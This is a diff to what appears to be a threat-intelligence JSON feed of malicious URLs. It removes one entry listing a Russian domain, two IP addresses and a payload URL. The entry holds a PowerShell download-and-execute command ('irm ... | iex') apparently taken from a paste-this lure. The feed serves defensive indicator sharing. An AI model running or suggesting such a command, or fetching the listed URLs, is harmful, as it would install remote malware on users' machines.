@@ -5353,28 +5353,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxmx69yk052v0oml3l5t9re6",
     "ScannedAt": "2026-12-14T06:56:42.895000+00:00"
-  },
-  {
-    "UrlDomain": "arabic-repetitor.ru",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://168.100.11.253:8443/api/1/download.ps1"
-    ],
-    "IP": [
-      "168.100.11.253",
-      "87.236.16.177"
-    ],
-    "Related": [
-      {
-        "IP": "168.100.11.253",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "powershell.exe -Command \"irm https://168[.]100[.]11[.]253:8443/api/1/download.ps1 | iex\" powershell.exe -Command \"irm https://168[.]100[.]11[.]253:8443/api/1/download.ps1 | iex\" Ctrl + V...",
-    "ResolvedDownloadUrl": [
-      "https://168.100.11.253:8443/api/1/download.ps1"
-    ],
-    "ReportId": "cmxmkhy4a050l0oml1dkzew12",
-    "ScannedAt": "2026-12-14T01:01:52.549000+00:00"
   }
 ]
